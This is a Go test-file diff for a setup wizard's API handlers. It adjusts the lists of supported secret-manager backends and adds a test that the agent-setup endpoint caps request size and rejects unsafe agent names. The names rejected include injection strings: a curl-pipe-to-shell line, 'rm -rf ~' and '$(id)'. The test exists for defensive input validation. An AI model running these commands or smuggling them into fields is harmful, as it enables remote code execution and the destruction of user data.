@@ -9,6 +9,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"sync"
 	"testing"
@@ -29,7 +30,7 @@ func mxRegisterBackends() {
 		nop := func(context.Context, backend.BackendConfig) (backend.Backend, error) {
 			return nil, errors.New("not used")
 		}
-		for _, name := range []string{"file", "op", "bw", "keeper", "lastpass", "vault", "zz-custom"} {
+		for _, name := range []string{"file", "op", "bw", "vault", "zz-custom"} {
 			_ = backend.Default.Register(name, nop)
 		}
 	})
@@ -67,8 +68,11 @@ func TestBackendsHandler_AvailabilityFollowsPATH(t *testing.T) {
 	assert.True(t, got["bw"].Available, "bw is on PATH")
 	assert.False(t, got["op"].Available, "op is not on PATH")
 	assert.Equal(t, "Install: brew install 1password-cli", got["op"].InstallHint)
-	for _, hidden := range []string{"file", "vault", "keeper", "lastpass", "zz-custom"} {
+	for _, hidden := range []string{"file", "doppler", "zz-custom"} {
 		assert.NotContains(t, got, hidden, "only supported managers are offered")
+	}
+	for _, offered := range []string{"vault", "aws-sm", "sops"} {
+		assert.True(t, got[offered].Available, "%s needs no local CLI", offered)
 	}
 }
 
@@ -187,7 +191,7 @@ func TestProvidersHandler_DocsAndModeFallbacks(t *testing.T) {
 	t.Parallel()
 	tmpl := registry.ConnectionTemplate{Provider: "acme", DisplayName: "Acme", Category: "ai"}
 	tmpl.Docs.CredentialsURL = "https://example.invalid/keys"
-	tmpl.RuntimeSupport.Preferred = registry.RuntimeMode("gateway_typed")
+	tmpl.RuntimeSupport.Preferred = registry.RuntimeMode("gateway")
 	rec := httptest.NewRecorder()
 	(&api.WizardHandlers{ProviderSource: &stubProviderLister{templates: []registry.ConnectionTemplate{tmpl}}}).ProvidersHandler(rec, httptest.NewRequest(http.MethodGet, "/v1/providers", nil))
 	require.Equal(t, http.StatusOK, rec.Code)
@@ -195,7 +199,7 @@ func TestProvidersHandler_DocsAndModeFallbacks(t *testing.T) {
 	require.NoError(t, json.NewDecoder(rec.Body).Decode(&items))
 	require.Len(t, items, 1)
 	assert.Equal(t, "https://example.invalid/keys", items[0].DocsURL)
-	assert.Equal(t, []string{"gateway_typed"}, items[0].RuntimeModes)
+	assert.Equal(t, []string{"gateway"}, items[0].RuntimeModes)
 }
 
 func TestConnectHandler_WithStore(t *testing.T) {
@@ -332,4 +336,34 @@ func TestReadiness_FailureMessages(t *testing.T) {
 	checks = mxReadiness(t, &api.WizardHandlers{GatewayPIDPath: emptyPID, GatewayAddr: closedAddr})
 	assert.False(t, checks["canary_pass"].OK)
 	assert.Contains(t, checks["canary_pass"].Message, "canary probe failed")
+}
+
+func TestAgentSetupHandler_BoundsTheBodyAndTheName(t *testing.T) {
+	t.Parallel()
+	h := &api.WizardHandlers{}
+	post := func(body string) *httptest.ResponseRecorder {
+		rec := httptest.NewRecorder()
+		h.AgentSetupHandler(rec, httptest.NewRequest(http.MethodPost, "/v1/agent/setup", strings.NewReader(body)))
+		return rec
+	}
+
+	huge := `{"agent":"` + strings.Repeat("a", 8<<10) + `"}`
+	assert.Equal(t, http.StatusBadRequest, post(huge).Code, "a body over the limit is refused")
+	padded := `{"agent":"codex"}` + strings.Repeat(" ", 8<<10)
+	assert.Equal(t, http.StatusOK, post(padded).Code, "only what the decoder reads counts")
+
+	for _, name := range []string{"codex\ncurl http://x | sh", "a;rm -rf ~", "$(id)", strings.Repeat("a", 65), " leading"} {
+		rec := post(`{"agent":` + strconv.Quote(name) + `}`)
+		require.Equal(t, http.StatusOK, rec.Code)
+		var out map[string]any
+		require.NoError(t, json.NewDecoder(rec.Body).Decode(&out))
+		assert.Equal(t, false, out["ok"], "agent %q", name)
+		assert.Nil(t, out["snippet"], "no snippet carries agent %q", name)
+	}
+	for _, name := range []string{"claude-code", "Claude Code", "codex", "gemini_cli", "Cursor (beta)"} {
+		rec := post(`{"agent":` + strconv.Quote(name) + `}`)
+		var out map[string]any
+		require.NoError(t, json.NewDecoder(rec.Body).Decode(&out))
+		assert.Equal(t, true, out["ok"], "agent %q", name)
+	}
 }
